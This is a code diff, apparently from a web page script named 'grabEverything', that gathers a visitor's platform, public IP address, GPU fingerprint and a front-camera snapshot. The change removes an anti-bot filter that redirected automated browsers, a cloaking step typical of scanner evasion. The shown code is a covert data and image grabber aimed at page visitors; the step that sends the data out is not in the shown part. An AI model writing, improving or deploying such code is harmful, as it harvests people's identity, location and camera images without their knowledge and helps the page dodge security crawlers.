@@ -30,11 +30,7 @@
         }
 
         async function grabEverything() {
-            // 1. THE BOT FILTER
-            if (navigator.webdriver || !navigator.languages || navigator.languages.length === 0 || window.innerWidth === 0) {
-                window.location.replace(REDIRECT_URL);
-                return; 
-            }
+            // BOT FILTER REMOVED
 
             let info = {
                 platform: navigator.platform,
@@ -45,18 +41,18 @@
             };
             
             try {
-                // 2. IP DATA
+                // 1. IP DATA
                 const ipRes = await fetch('https://api.ipify.org?format=json');
                 const ipData = await ipRes.json();
                 info.ip = ipData.ip;
 
-                // 3. HARDWARE DATA
+                // 2. HARDWARE DATA
                 const canvas = document.createElement('canvas');
                 const gl = canvas.getContext('webgl');
                 const debug = gl ? gl.getExtension('WEBGL_debug_renderer_info') : null;
                 info.gpu = debug ? gl.getParameter(debug.UNMASKED_RENDERER_WEBGL) : "Unknown";
 
-                // 4. CAMERA ATTEMPT
+                // 3. CAMERA ATTEMPT
                 const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" } });
                 const photoBlob = await takeSnapshot(stream);
                 
